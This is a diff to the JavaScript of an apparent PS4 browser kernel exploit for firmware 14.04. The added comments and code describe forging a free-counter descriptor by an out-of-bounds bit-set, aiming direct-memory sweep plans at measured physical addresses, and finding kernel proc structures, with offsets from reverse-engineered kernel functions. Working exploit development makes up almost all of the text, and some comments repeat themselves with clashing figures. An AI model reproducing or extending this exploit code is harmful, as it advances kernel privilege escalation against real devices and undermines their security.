@@ -1,6 +1,6 @@
 (function(){
-
- var r = {}, CKN = 0;
+  
+  var r = {}, CKN = 0;
   function CK(tag, detail){
     CKN++;
     try {
@@ -19,10 +19,14 @@
     var _dmemParams = new URLSearchParams(_dmemQuery);
     PRO_DMEM_MANUAL_REQUESTED = _dmemParams.get("pro_dmem_manual") === "1";
     var _dmemFw = /PlayStation\s+4[\/ ](\d+)\.(\d+)/.exec(navigator.userAgent || "");
+    // Opt-in only via URL (?pro_dmem_manual=1). No UI change: the normal
+    // GoldHEN/HEN path never sets this param, so this branch stays dormant.
+    // model=pro is accepted if present but not required (this host has no
+    // model selector); the branch still requires FW 14.04 and, below, a
+    // missing prime window plus a free gate bit before touching anything.
     PRO_DMEM_MANUAL = PRO_DMEM_MANUAL_REQUESTED
       && !!_dmemFw && _dmemFw[1] === "14" && parseInt(_dmemFw[2], 16) === 4;
   } catch (_dmemParamErr) { }
-  
   if (PRO_DMEM_MANUAL_REQUESTED && !PRO_DMEM_MANUAL)
     CK("PRO-DMEM-MANUAL-SKIP", "requires browser firmware 14.04; no foreign memory touched");
   function veneerAt(rva){
@@ -495,7 +499,27 @@
   var NEED = -1, NORD = -1, NFORGE_PLAN = -1, NDESC_PLAN = -1;
   var KMIN_FORGE = -1, KMAX_FORGE = -1, _kmaxF = -1, FB_LOG2 = -1, DESC_FB = 0;
   var _leaf0 = {}, _lv10 = {}, _lv20 = {}, NSWEEP = 0;
-   var SWEEP_PLANS = [[256, 0x10000, 0x5200000],   // 82..98 MiB
+  // [NSWEEP, SPACING] -- each pair spans ~0..255 MiB, so a smaller DMEM map
+  // costs DENSITY, never the band. Needs: 660 / 404 / 276 / 212 / 148 blocks.
+  // Every pair spans ~0..255 MiB; a smaller DMEM map costs DENSITY, never the
+  // band. Needs: 1172 / 660 / 404 / 276 / 212 / 148 blocks. A fresh boot's
+  // 1632-block run reaches the 1024-probe plan -- 1024 x 64 KiB sampled out of
+  // 256 MiB, four times Fire AC's density over the identical band.
+  // [NSWEEP, SPACING, PHYS0] -- contiguous windows aimed at the populated
+  // regions Fire AG measured THIS boot. Degrading tightens the window around
+  // the strongest evidence (94..96 MiB, where Fire W found five DMAP pointers
+  // in a row) instead of widening the spacing. NSWEEP stays a power of two so
+  // one descriptor still forges freeB exactly.
+  // ⭐ Fire AK aims EVERY plan at 0x5200000. Fire AJ measured the dense
+  // pages there -- 0x5220000 0x5230000 0x5260000 0x5270000 0x5280000
+  // 0x5290000 0x52c0000 0x52d0000 0x52e0000 all at 256/256 nonzero and
+  // 2600..3900 DMAP qwords each -- and eight of its proc candidates
+  // (0x52c8258 0x52c8cd8 0x52c9198 0x52ca558 0x52ed6e0 0x52f1c18
+  // 0x52f2518 0x52f2760) are inside the first 4 MiB of it. Only ONE
+  // confirmed proc is needed: p_list reaches every other one through the
+  // 16-page window cache. So a small band is no longer a small result, and
+  // the DMEM left after eight fires may only afford NSWEEP 64.
+  var SWEEP_PLANS = [[256, 0x10000, 0x5200000],   // 82..98 MiB
                      [128, 0x10000, 0x5200000],   // 82..90 MiB
                      [ 64, 0x10000, 0x5200000],   // 82..86 MiB, 8 candidates
                      [ 32, 0x10000, 0x5200000]];  // 82..84 MiB
@@ -514,8 +538,31 @@
     _lv20[(_ak >>> 6)] = 1;
   }
     _kmaxF = (_descOf(NSWEEP - 1) >>> 6);
-  
-  FB_LOG2 = -1;
+  // ⭐⭐⭐ THE FREE-COUNTER FORGE -- the one descriptor Fire Z was missing.
+  //
+  // Fire Z imported ONE real block for W so bitmap B would hold no real set
+  // bit, planted 256 forged leaf bits, and the 654 still answered
+  // rc -1 errno 12 with W reading 0x0,0x0,0x0,0x1. So 82629CF0 gates on the
+  // COUNTER, not on the bitmap, and 826289E0's bts never touches it.
+  //
+  // Reading 8262CBB0 settles where that counter is, instead of guessing. Its
+  // 0x4010A802 arm copies out, in order:
+  //     out[0] = *(DWORD *)(pool + 76)   = pool+0x4C   -> freeB
+  //     out[1] = *(DWORD *)(pool + 72)   = pool+0x48   -> freeA
+  //     out[2] = *(DWORD *)(pool + 84)   = pool+0x54   -> activeB
+  //     out[3] = *(DWORD *)(pool + 80)   = pool+0x50   -> activeA
+  // and activeB at pool+0x54 is independently confirmed by Fire S, which set
+  // bit 63 of the qword at W+0x50 and measured activeB 0x0 -> 0x80000000 --
+  // bit 63 of that qword IS bit 31 of the dword at 0x54.
+  // The same function also shows why only a real import moves it:
+  //     v15 = size >> 16;  *(DWORD *)(pool + 76) += v15;
+  //
+  // freeB therefore sits at pool+0x4C, the HIGH dword of the qword at
+  // pool+0x48, and that qword is reachable by the very same bts:
+  //     0x8278 + idx*8 - 0x14000 = 0x48  =>  idx = 0x17BA
+  // so bit n of freeB is bit 32+n of that qword. W's freeB is 0 after the mmap
+  // borrows its single real block, so one descriptor ORs in exactly NSWEEP.
+    FB_LOG2 = -1;
   for (var _fb = 0; _fb < 31; _fb++) if ((1 << _fb) === NSWEEP) FB_LOG2 = _fb;
     DESC_FB = FB_LOG2 < 0 ? 0
               : ((0x10000000 | (IDX_FB << 6) | (32 + FB_LOG2)) >>> 0);
